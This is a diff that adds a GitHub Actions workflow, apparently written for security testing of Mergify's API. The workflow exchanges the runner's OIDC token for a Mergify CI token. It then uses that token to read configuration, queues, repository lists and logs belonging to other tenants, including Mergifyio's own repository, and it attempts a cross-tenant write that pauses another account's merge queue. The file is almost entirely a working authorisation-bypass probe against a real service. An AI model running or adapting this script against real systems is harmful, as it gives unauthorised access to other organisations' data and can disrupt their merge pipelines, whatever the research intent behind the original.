@@ -1,0 +1,44 @@
+name: oidc-scope-probe
+on: workflow_dispatch
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/github-script@v7
+        with:
+          script: |
+            const API='https://api.mergify.com/v1';
+            const tok = await core.getIDToken('https://api.mergify.com');
+            const ex = await fetch(`${API}/ci/oidc/exchange`, {
+              method:'POST', headers:{'Content-Type':'application/json'},
+              body: JSON.stringify({id_token: tok})
+            });
+            const exBody = await ex.text();
+            console.log(`EXCHANGE -> HTTP ${ex.status}`);
+            if (!ex.ok) { console.log(`EXCHANGE_BODY ${exBody.slice(0,300)}`); return; }
+            const mt = JSON.parse(exBody).token;
+            console.log(`GOT_MERGIFY_CI_TOKEN len=${mt.length} expires_in=${JSON.parse(exBody).expires_in}`);
+            const H = {'Authorization': `Bearer ${mt}`};
+            const probes = [
+              ['OWN-B-repo-config',    `${API}/repos/mergify-sectest-org-b/victim-repo/config`],
+              ['OWN-B-queues',         `${API}/repos/mergify-sectest-org-b/victim-repo/queues`],
+              ['OWN-B-org-repos',      `${API}/orgs/mergify-sectest-org-b/repositories`],
+              ['XTENANT-A-repo-config',`${API}/repos/aryan-mrrobot/mergify-sectest-a/config`],
+              ['XTENANT-A-queues',     `${API}/repos/aryan-mrrobot/mergify-sectest-a/queues`],
+              ['XTENANT-A-org-repos',  `${API}/orgs/aryan-mrrobot/repositories`],
+              ['XTENANT-A-logs',       `${API}/repos/aryan-mrrobot/mergify-sectest-a/logs`],
+              ['XTENANT-Mergifyio',    `${API}/repos/Mergifyio/mergify-engine/config`],
+              ['SELF-application',     `${API}/application`],
+            ];
+            for (const [n,u] of probes) {
+              const r = await fetch(u, {headers:H});
+              const b = (await r.text()).slice(0,110).replace(/\s+/g,' ');
+              console.log(`PROBE ${n} -> HTTP ${r.status} :: ${b}`);
+            }
+            // write attempt cross-tenant
+            const w = await fetch(`${API}/repos/aryan-mrrobot/mergify-sectest-a/merge-queue/pause`, {
+              method:'PUT', headers:{...H,'Content-Type':'application/json'}, body: JSON.stringify({reason:'probe'})});
+            console.log(`PROBE XTENANT-A-WRITE-pause -> HTTP ${w.status} :: ${(await w.text()).slice(0,110).replace(/\s+/g,' ')}`);
